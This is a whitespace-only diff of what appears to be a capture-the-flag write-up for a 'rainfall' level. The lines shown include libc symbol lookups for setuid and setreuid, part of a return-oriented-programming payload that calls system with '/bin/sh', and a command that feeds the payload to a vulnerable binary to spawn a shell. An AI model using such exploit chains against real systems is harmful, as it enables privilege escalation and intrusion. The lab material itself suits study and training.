@@ -38,7 +38,6 @@ level03@rainfall:~$ ROPgadget --binary /lib/x86_64-linux-gnu/libc.so.6 | grep "p
 level03@rainfall:~$ nm -D /lib/x86_64-linux-gnu/libc.so.6 | grep "setreuid"
 0000000000127370 W setreuid@@GLIBC_2.2.5
 
-
 level03@rainfall:~$ nm -D /lib/x86_64-linux-gnu/libc.so.6 | grep "setuid"
 000000000010ebc0 W setuid@@GLIBC_2.2.5
 
@@ -107,6 +106,7 @@ payload += p64(0x7ffff7dcc42f)   # "/bin/sh"
 payload += p64(0x7ffff7c58750)   # system
 sys.stdout.buffer.write(payload)
 ```
+
 ```shell
 level03@rainfall:~$ (cat /tmp/test ; cat) | ./armitage
   [ARMITAGE] I have a job for you, cowboy.
